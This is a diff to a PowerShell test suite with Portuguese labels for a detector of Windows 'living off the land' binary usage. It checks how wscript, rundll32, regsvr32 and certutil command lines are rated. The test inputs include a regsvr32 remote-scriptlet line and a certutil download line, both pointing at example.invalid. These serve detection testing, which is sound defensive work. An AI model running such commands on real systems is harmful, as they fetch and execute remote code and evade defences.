@@ -492,9 +492,19 @@ Invoke-Test "MSHTA com script inline exige contexto" {
 }
 Invoke-Test "Host de scripts informa arquivo sem presumir ameaça" {
     $result = Get-LolbinUsageAssessment -Executable "wscript.exe" -Arguments '"C:\Scripts\rotina.vbs"'
-    if ($result -notmatch "Arquivo de script informado ao host" -or $result -match '(?i)malware|malicioso') {
+    if ($result -notmatch "Uso identificado" -or $result -notmatch "Arquivo de script informado ao host" -or $result -match "Requer contexto|(?i)malware|malicioso") {
         throw "Arquivo de script não foi descrito de forma neutra: $result"
     }
+}
+Invoke-Test "Rundll32 com DLL e ponto de entrada permanece informativo" {
+    $result = Get-LolbinUsageAssessment -Executable "rundll32.exe" -Arguments "C:\Windows\System32\shell32.dll,Control_RunDLL"
+    if ($result -notmatch "Uso identificado" -or $result -match "Requer contexto") {
+        throw "Uso convencional de DLL foi elevado indevidamente: $result"
+    }
+}
+Invoke-Test "Regsvr32 com referência remota exige contexto" {
+    $result = Get-LolbinUsageAssessment -Executable "regsvr32.exe" -Arguments "/s /n /u /i:https://example.invalid/component.sct scrobj.dll"
+    if ($result -notmatch "Requer contexto") { throw "Referência remota via Regsvr32 não identificada: $result" }
 }
 Invoke-Test "Certutil com URL registra padrão de transferência" {
     $result = Get-LolbinUsageAssessment -Executable "certutil.exe" -Arguments "-urlcache -split -f https://example.invalid/file.bin"
